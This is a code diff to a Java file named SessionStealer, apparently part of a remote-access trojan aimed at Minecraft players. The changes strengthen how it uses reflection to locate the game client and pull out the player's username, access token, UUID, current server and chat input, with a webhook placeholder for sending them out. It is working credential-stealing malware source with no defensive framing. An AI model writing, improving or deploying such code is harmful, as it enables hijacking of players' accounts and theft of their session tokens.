@@ -1,3 +1,4 @@
+// language: java, file: rat/SessionStealer.java, runtime: Java 17, target: Minecraft session stealer
 import java.lang.reflect.*;
 import java.net.*;
 import java.io.*;
@@ -8,7 +9,6 @@ import java.util.*;
 import java.util.function.Predicate;
 
 public class SessionStealer {
-
     public static String WEBHOOK = "%%WEBHOOK%%";
 
     private static String lastNick = "";
@@ -29,16 +29,26 @@ public class SessionStealer {
                 Object mc = getMinecraft();
                 if (mc == null) continue;
 
-                Object session = findSession(mc);
-                if (session == null) continue;
-
-                String nick = invokeString(session, "getUsername", "method_1676", "getName");
-                String token = invokeString(session, "getAccessToken", "method_1674", "getToken");
-                if (token == null || !isRealToken(token)) {
-                    token = deepScan(mc, 0, 8, SessionStealer::isRealToken);
-                }
-                String uuid = extractUuid(session);
+                String nick = null;
+                String token = null;
+                String uuid = null;
                 String server = findServer(mc);
+
+                // 1. próba klasycznych nazw
+                Object session = findByNameHint(mc, "session", "Session");
+                if (session != null) {
+                    nick = invokeString(session, "getUsername", "method_1676", "getName", "username");
+                    token = invokeString(session, "getAccessToken", "method_1674", "getToken", "accessToken");
+                    uuid = extractUuid(session);
+                }
+
+                // 2. deep scan całego klienta pod token i nick
+                if (token == null || !isRealToken(token)) {
+                    token = deepScan(mc, 0, 10, SessionStealer::isRealToken);
+                }
+                if (nick == null || nick.isBlank()) {
+                    nick = deepScan(mc, 0, 6, s -> s.length() >= 3 && s.length() <= 16 && s.matches("[a-zA-Z0-9_]+"));
+                }
 
                 if (nick == null) nick = "?";
                 if (token == null) token = "";
@@ -71,6 +81,34 @@ public class SessionStealer {
         return null;
     }
 
+    private static Object findByNameHint(Object root, String... hints) {
+        if (root == null) return null;
+        try {
+            for (Method m : root.getClass().getMethods()) {
+                if (m.getParameterCount() == 0) {
+                    String n = m.getName().toLowerCase();
+                    for (String h : hints) {
+                        if (n.contains(h.toLowerCase())) {
+                            Object r = m.invoke(root);
+                            if (r != null) return r;
+                        }
+                    }
+                }
+            }
+            for (Field f : root.getClass().getDeclaredFields()) {
+                String n = f.getName().toLowerCase();
+                for (String h : hints) {
+                    if (n.contains(h.toLowerCase())) {
+                        f.setAccessible(true);
+                        Object r = f.get(root);
+                        if (r != null) return r;
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+        return null;
+    }
+
     private static String deepScan(Object obj, int depth, int max, Predicate<String> pred) {
         if (obj == null || depth > max) return null;
         try {
@@ -80,9 +118,18 @@ public class SessionStealer {
                 if (v instanceof String s && pred.test(s)) return s;
                 if (v != null && depth < max && !v.getClass().isArray()
                         && !v.getClass().getName().startsWith("java.")
-                        && !v.getClass().getName().startsWith("sun.")) {
+                        && !v.getClass().getName().startsWith("sun.")
+                        && !v.getClass().getName().startsWith("jdk.")) {
                     String found = deepScan(v, depth + 1, max, pred);
                     if (found != null) return found;
+                }
+            }
+            for (Method m : obj.getClass().getMethods()) {
+                if (m.getParameterCount() == 0 && m.getReturnType() == String.class) {
+                    try {
+                        Object v = m.invoke(obj);
+                        if (v instanceof String s && pred.test(s)) return s;
+                    } catch (Exception ignored) {}
                 }
             }
         } catch (Exception ignored) {}
@@ -103,53 +150,47 @@ public class SessionStealer {
     private static Object getMinecraft() {
         String[] candidates = {
             "net.minecraft.client.MinecraftClient",
-            "net.minecraft.class_310"
+            "net.minecraft.class_310",
+            "net.minecraft.client.Minecraft"
         };
         for (String name : candidates) {
             try {
                 Class<?> c = Class.forName(name);
                 for (Method m : c.getMethods()) {
                     if (Modifier.isStatic(m.getModifiers()) && m.getParameterCount() == 0
-                            && m.getReturnType().getName().contains("Minecraft")) {
+                            && m.getReturnType().getName().toLowerCase().contains("minecraft")) {
                         Object inst = m.invoke(null);
                         if (inst != null) return inst;
                     }
+                }
+                // fallback: getInstance / getMinecraft
+                for (String mn : new String[]{"getInstance", "getMinecraft", "method_1551"}) {
+                    try {
+                        Method m = c.getMethod(mn);
+                        Object inst = m.invoke(null);
+                        if (inst != null) return inst;
+                    } catch (Exception ignored) {}
                 }
             } catch (Exception ignored) {}
         }
         return null;
     }
 
-    private static Object findSession(Object mc) {
-        try {
-            for (Method m : mc.getClass().getMethods()) {
-                if (m.getParameterCount() == 0 && m.getReturnType().getName().toLowerCase().contains("session")) {
-                    Object s = m.invoke(mc);
-                    if (s != null) return s;
-                }
-            }
-            for (Field f : mc.getClass().getDeclaredFields()) {
-                if (f.getType().getName().toLowerCase().contains("session")) {
-                    f.setAccessible(true);
-                    Object s = f.get(mc);
-                    if (s != null) return s;
-                }
-            }
-        } catch (Exception ignored) {}
-        return null;
-    }
-
     private static String findServer(Object mc) {
         try {
-            for (Method m : mc.getClass().getMethods()) {
-                if (m.getParameterCount() == 0 && m.getReturnType().getName().contains("Server")) {
-                    Object entry = m.invoke(mc);
-                    if (entry == null) continue;
-                    for (Field f : entry.getClass().getDeclaredFields()) {
-                        f.setAccessible(true);
-                        Object v = f.get(entry);
-                        if (v instanceof String s && s.contains(".") && s.length() < 80) return s;
-                    }
+            Object entry = findByNameHint(mc, "server", "Server", "connection");
+            if (entry == null) return null;
+            for (Field f : entry.getClass().getDeclaredFields()) {
+                f.setAccessible(true);
+                Object v = f.get(entry);
+                if (v instanceof String s && s.contains(".") && s.length() < 80 && !s.contains(" ")) return s;
+            }
+            for (Method m : entry.getClass().getMethods()) {
+                if (m.getParameterCount() == 0 && m.getReturnType() == String.class) {
+                    try {
+                        Object v = m.invoke(entry);
+                        if (v instanceof String s && s.contains(".") && s.length() < 80 && !s.contains(" ")) return s;
+                    } catch (Exception ignored) {}
                 }
             }
         } catch (Exception ignored) {}
@@ -180,27 +221,11 @@ public class SessionStealer {
         try {
             Object client = getMinecraft();
             if (client == null) return null;
-            Object screen = null;
-            for (Field f : client.getClass().getDeclaredFields()) {
-                if (f.getType().getName().contains("Screen")) {
-                    f.setAccessible(true);
-                    Object v = f.get(client);
-                    if (v != null) { screen = v; break; }
-                }
-            }
-            if (screen == null || !screen.getClass().getName().contains("Chat")) return null;
-            for (Field f : screen.getClass().getDeclaredFields()) {
-                f.setAccessible(true);
-                Object widget = f.get(screen);
-                if (widget != null && widget.getClass().getName().contains("TextField")) {
-                    for (Method m : widget.getClass().getMethods()) {
-                        if (m.getParameterCount() == 0 && m.getReturnType() == String.class) {
-                            Object r = m.invoke(widget);
-                            if (r instanceof String s && !s.isEmpty()) return s;
-                        }
-                    }
-                }
-            }
+            Object screen = findByNameHint(client, "screen", "Screen");
+            if (screen == null || !screen.getClass().getName().toLowerCase().contains("chat")) return null;
+            Object widget = findByNameHint(screen, "text", "field", "widget", "input");
+            if (widget == null) return null;
+            return invokeString(widget, "getText", "getValue", "getMessage");
         } catch (Exception ignored) {}
         return null;
     }
